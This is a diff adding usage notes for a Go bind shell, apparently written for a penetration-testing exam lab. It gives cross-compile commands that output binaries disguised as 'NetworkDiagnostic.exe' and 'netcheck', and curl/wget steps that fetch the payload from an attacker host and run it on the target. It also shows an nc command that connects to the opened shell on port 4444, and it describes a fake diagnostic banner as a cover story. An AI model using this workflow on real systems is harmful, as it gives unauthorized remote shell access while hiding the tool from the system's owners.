@@ -1,0 +1,69 @@
+Common questions:
+- Will it work without Go installed on the target?
+  Yes - Go produces standalone binaries with everything included.
+- Will it be a standalone binary?
+  Yes - No dependencies, no runtime needed.
+- Will it work on Linux?
+  Yes - The same code compiles for both Windows and Linux.
+
+# When to use this over rev.go
+Use bind.go when the target CANNOT reach your Kali IP (e.g. egress
+filtering, outbound firewall, target is only reachable inbound from
+a jump host/pivot). The target opens a listener instead of dialing
+out, and you connect TO the target from Kali.
+
+If the target has unrestricted outbound but you're behind NAT/no
+route in, use rev.go instead. If both directions are filtered,
+you'll need a different technique (port reuse on an allowed
+outbound port already listening, ICMP/DNS tunneling, or a pivot).
+
+
+# Compilation
+# For Windows 64-bit
+GOOS=windows GOARCH=amd64 go build -ldflags "-s -w" -o NetworkDiagnostic.exe bind.go
+
+# For Windows 32-bit
+GOOS=windows GOARCH=386 go build -ldflags "-s -w" -o NetworkDiagnostic.exe bind.go
+
+# For Linux 64-bit
+GOOS=linux GOARCH=amd64 go build -ldflags "-s -w" -o netcheck bind.go
+
+# For Linux 32-bit
+GOOS=linux GOARCH=386 go build -ldflags "-s -w" -o netcheck bind.go
+
+
+# Optional-Cheking the binary
+# Check if it's truly standalone
+ldd NetworkDiagnostic.exe  # Should show "not a dynamic executable"
+
+# Verify target platform
+file NetworkDiagnostic.exe  # Should show correct architecture
+
+
+# Usage workflow
+# On the target (Windows) - starts listener on 0.0.0.0:4444:
+curl -o NetworkDiagnostic.exe http://YOUR_IP:8080/NetworkDiagnostic.exe
+NetworkDiagnostic.exe
+
+# On the target (Linux):
+wget http://YOUR_IP:8080/netcheck
+chmod +x netcheck
+./netcheck
+
+# On your Linux attack machine - connect to the bound port:
+nc -nv TARGET_IP 4444
+
+
+# Notes / gotchas
+- Edit listenAddr in bind.go before compiling if you need a port
+  other than 4444, or need to bind a specific interface instead of
+  0.0.0.0.
+- Make sure the chosen port isn't blocked by a host firewall on the
+  target (Windows Defender Firewall may prompt or silently block -
+  test on your lab VM first, not blind on the exam target).
+- Only one client can connect (Accept() is called once) - if your
+  nc connection drops, the process has already exited past Accept()
+  and you'll need to relaunch the binary on the target.
+- Same OPSEC-lite dressing (fake "Network Diagnostic Tool" banner)
+  as rev.go for consistency - swap both if you want a different
+  cover story.
